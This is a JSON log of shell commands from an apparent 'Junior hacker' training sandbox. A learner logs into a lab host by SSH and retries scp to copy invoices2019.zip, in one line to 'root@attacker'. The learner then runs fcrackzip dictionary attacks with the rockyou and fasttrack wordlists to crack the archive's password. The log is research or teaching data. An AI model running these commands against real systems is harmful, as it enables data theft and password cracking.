@@ -1,0 +1,947 @@
+{
+ "session_id": "svabensky-Junior_hacker_2021-02-08_sandbox-7-2",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1613038587.0,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ssh admin@10.1.26.9",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "ls",
+   "t_start": 2.0,
+   "t_enter": 2.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "scp admin@server:invoices2019.zip /local/directory/",
+   "t_start": 48.0,
+   "t_enter": 48.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "ls",
+   "t_start": 213.0,
+   "t_enter": 213.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "scp admin@server:invoices2019.zip root@attacker:downloads",
+   "t_start": 322.0,
+   "t_enter": 322.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "scp admin@server:invoices2019.zip /local/directory/",
+   "t_start": 334.0,
+   "t_enter": 334.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "scp admin@server:invoices2019.zip downloads",
+   "t_start": 347.0,
+   "t_enter": 347.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "cd Downloads",
+   "t_start": 366.0,
+   "t_enter": 366.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ls",
+   "t_start": 367.0,
+   "t_enter": 367.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "cd..",
+   "t_start": 375.0,
+   "t_enter": 375.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "cd ..",
+   "t_start": 379.0,
+   "t_enter": 379.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "ls",
+   "t_start": 380.0,
+   "t_enter": 380.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "ls",
+   "t_start": 408.0,
+   "t_enter": 408.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "scp admin@ipadres:invoices2019.zip /downloads",
+   "t_start": 826.0,
+   "t_enter": 826.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /downloads",
+   "t_start": 863.0,
+   "t_enter": 863.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Downloads",
+   "t_start": 922.0,
+   "t_enter": 922.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "scp admin@10.1.26.9:invoices2019.zip/Downloads",
+   "t_start": 952.0,
+   "t_enter": 952.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Downloads",
+   "t_start": 1035.0,
+   "t_enter": 1035.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "scp -i admin@10.1.26.9:invoices2019.zip /Downloads",
+   "t_start": 1269.0,
+   "t_enter": 1269.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "scp -i admin@10.1.26.9:invoices2019.zip /local/directory/",
+   "t_start": 1482.0,
+   "t_enter": 1482.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /local/directory/",
+   "t_start": 1488.0,
+   "t_enter": 1488.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Downloads",
+   "t_start": 1497.0,
+   "t_enter": 1497.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Downloads",
+   "t_start": 1660.0,
+   "t_enter": 1660.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "ls",
+   "t_start": 1671.0,
+   "t_enter": 1671.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "cd Downloads",
+   "t_start": 1675.0,
+   "t_enter": 1675.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "ls",
+   "t_start": 1676.0,
+   "t_enter": 1676.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "ls",
+   "t_start": 1684.0,
+   "t_enter": 1684.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "cd ..",
+   "t_start": 1690.0,
+   "t_enter": 1690.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "ls",
+   "t_start": 1692.0,
+   "t_enter": 1692.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Downloads",
+   "t_start": 1782.0,
+   "t_enter": 1782.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ls",
+   "t_start": 1792.0,
+   "t_enter": 1792.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "cd Downloads",
+   "t_start": 1796.0,
+   "t_enter": 1796.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "ls",
+   "t_start": 1797.0,
+   "t_enter": 1797.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "cd ..",
+   "t_start": 1802.0,
+   "t_enter": 1802.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Documents",
+   "t_start": 1820.0,
+   "t_enter": 1820.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "cd Documents",
+   "t_start": 1830.0,
+   "t_enter": 1830.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "ls",
+   "t_start": 1831.0,
+   "t_enter": 1831.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "cd ..",
+   "t_start": 1838.0,
+   "t_enter": 1838.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Documents",
+   "t_start": 1841.0,
+   "t_enter": 1841.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Documents",
+   "t_start": 1850.0,
+   "t_enter": 1850.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "ls",
+   "t_start": 1867.0,
+   "t_enter": 1867.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "cd Documents",
+   "t_start": 1879.0,
+   "t_enter": 1879.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "ls",
+   "t_start": 1880.0,
+   "t_enter": 1880.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Documents",
+   "t_start": 1884.0,
+   "t_enter": 1884.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "ls",
+   "t_start": 1887.0,
+   "t_enter": 1887.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "cd ..",
+   "t_start": 2058.0,
+   "t_enter": 2058.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /Documents",
+   "t_start": 2061.0,
+   "t_enter": 2061.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /root/Downloads",
+   "t_start": 2089.0,
+   "t_enter": 2089.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "cd Downloads",
+   "t_start": 2097.0,
+   "t_enter": 2097.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "ls",
+   "t_start": 2098.0,
+   "t_enter": 2098.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "cd ..",
+   "t_start": 2789.0,
+   "t_enter": 2789.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "cd Downloads",
+   "t_start": 2804.0,
+   "t_enter": 2804.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "ls",
+   "t_start": 2805.0,
+   "t_enter": 2805.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "sudo cp /usr/share/wordlists/rockyou.txt.gz rockyou.txt.gz",
+   "t_start": 2857.0,
+   "t_enter": 2857.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "fcrackzip --help",
+   "t_start": 2895.0,
+   "t_enter": 2895.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "cd ..",
+   "t_start": 3022.0,
+   "t_enter": 3022.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "sudo cp /usr/share/wordlists/rockyou.txt.gz rockyou.txt.gz",
+   "t_start": 3028.0,
+   "t_enter": 3028.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "sudo cp /wordlists/rockyou.txt.gz rockyou.txt.gz",
+   "t_start": 3042.0,
+   "t_enter": 3042.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "ls",
+   "t_start": 3046.0,
+   "t_enter": 3046.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "cd Public",
+   "t_start": 3064.0,
+   "t_enter": 3064.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "ls",
+   "t_start": 3066.0,
+   "t_enter": 3066.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "cd Templates",
+   "t_start": 3074.0,
+   "t_enter": 3074.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "cd ..",
+   "t_start": 3079.0,
+   "t_enter": 3079.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "cd Templates",
+   "t_start": 3084.0,
+   "t_enter": 3084.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 64,
+   "text": "ls",
+   "t_start": 3085.0,
+   "t_enter": 3085.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 65,
+   "text": "cd ..",
+   "t_start": 3088.0,
+   "t_enter": 3088.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 66,
+   "text": "cd Downloads",
+   "t_start": 3119.0,
+   "t_enter": 3119.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 67,
+   "text": "sudo -b invoices2019.zip",
+   "t_start": 3234.0,
+   "t_enter": 3234.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 68,
+   "text": "sudo cp -b invoices2019.zip",
+   "t_start": 3253.0,
+   "t_enter": 3253.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 69,
+   "text": "sudo cp --help",
+   "t_start": 3265.0,
+   "t_enter": 3265.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 70,
+   "text": "clear",
+   "t_start": 3362.0,
+   "t_enter": 3362.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 71,
+   "text": "cd..",
+   "t_start": 3366.0,
+   "t_enter": 3366.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 72,
+   "text": "cd ..",
+   "t_start": 3369.0,
+   "t_enter": 3369.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 73,
+   "text": "clear",
+   "t_start": 3374.0,
+   "t_enter": 3374.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 74,
+   "text": "cd Downloads",
+   "t_start": 3412.0,
+   "t_enter": 3412.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 75,
+   "text": "frackzip -u -D -p /usr/share/wordlist/rockyou.txt invoices2019.zip",
+   "t_start": 3455.0,
+   "t_enter": 3455.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 76,
+   "text": "cd ..",
+   "t_start": 3475.0,
+   "t_enter": 3475.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 77,
+   "text": "frackzip -u -D -p /usr/share/wordlist/rockyou.txt invoices2019.zip",
+   "t_start": 3477.0,
+   "t_enter": 3477.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 78,
+   "text": "sudo apt-get update",
+   "t_start": 3512.0,
+   "t_enter": 3512.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 79,
+   "text": "sudo apt-get install fcrackzip",
+   "t_start": 3535.0,
+   "t_enter": 3535.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 80,
+   "text": "fcrackzip -help",
+   "t_start": 3551.0,
+   "t_enter": 3551.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 81,
+   "text": "fcrackzip -D",
+   "t_start": 3565.0,
+   "t_enter": 3565.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 82,
+   "text": "fcrackzip --help",
+   "t_start": 3580.0,
+   "t_enter": 3580.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 83,
+   "text": "sudo cp/usr/share/wordlists/rockyou.txt.gz rockyou.txt.gz",
+   "t_start": 3693.0,
+   "t_enter": 3693.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 84,
+   "text": "sudo cp /usr/share/wordlists/rockyou.txt.gz rockyou.txt.gz",
+   "t_start": 3702.0,
+   "t_enter": 3702.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 85,
+   "text": "sudo cp /downloads/wordlists/rockyou.txt.gz rockyou.txt.gz",
+   "t_start": 3719.0,
+   "t_enter": 3719.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 86,
+   "text": "fcrackzip -v -u -D -p /home/root/rockyou.txt /home/root/Downloads/invoices2019.zip",
+   "t_start": 3845.0,
+   "t_enter": 3845.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 87,
+   "text": "ls",
+   "t_start": 3856.0,
+   "t_enter": 3856.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 88,
+   "text": "cd documents",
+   "t_start": 3983.0,
+   "t_enter": 3983.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 89,
+   "text": "cd Documents",
+   "t_start": 3987.0,
+   "t_enter": 3987.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 90,
+   "text": "ls",
+   "t_start": 3988.0,
+   "t_enter": 3988.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 91,
+   "text": "cd ..",
+   "t_start": 3992.0,
+   "t_enter": 3992.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 92,
+   "text": "cd Public",
+   "t_start": 3998.0,
+   "t_enter": 3998.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 93,
+   "text": "ls",
+   "t_start": 3999.0,
+   "t_enter": 3999.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 94,
+   "text": "cd ..",
+   "t_start": 4004.0,
+   "t_enter": 4004.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 95,
+   "text": "fcrackzip -v -u -D -p /usr/share/fasttrack.txt /home/root/Downloads/invoices2019.zip",
+   "t_start": 4117.0,
+   "t_enter": 4117.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 96,
+   "text": "fcrackzip -v -u -D -p /usr/share/fasttrack.txt /home/Downloads/invoices2019.zip",
+   "t_start": 4125.0,
+   "t_enter": 4125.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 97,
+   "text": "fcrackzip -v -u -D -p /usr/share/fasttrack.txt /root/Downloads/invoices2019.zip",
+   "t_start": 4140.0,
+   "t_enter": 4140.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 98,
+   "text": "fcrackzip -v -u -D -p /home/usr/share/fasttrack.txt /root/Downloads/invoices2019.zip",
+   "t_start": 4172.0,
+   "t_enter": 4172.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 99,
+   "text": "fcrackzip -v -u -D -p /usr/share/set/src/fasttrack.txt /root/Downloads/invoices2019.zip",
+   "t_start": 4343.0,
+   "t_enter": 4343.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 100,
+   "text": "fcrackzip -v -u -D -p /usr/share/set/src/fasttrack/wordlist.txt /root/Downloads/invoices2019.zip",
+   "t_start": 4378.0,
+   "t_enter": 4378.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 101,
+   "text": "fcrackzip -v -u -D -p /usr/share/wordlist/fasttrack.txt /root/Downloads/invoices2019.zip",
+   "t_start": 4421.0,
+   "t_enter": 4421.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 102,
+   "text": "fcrackzip -v -u -D -p /root/desktop/fasttrack.txt /root/Downloads/invoices2019.zip",
+   "t_start": 4501.0,
+   "t_enter": 4501.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 103,
+   "text": "fcrackzip -v -u -D -p /root/Desktop/fasttrack.txt /root/Downloads/invoices2019.zip",
+   "t_start": 4514.0,
+   "t_enter": 4514.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
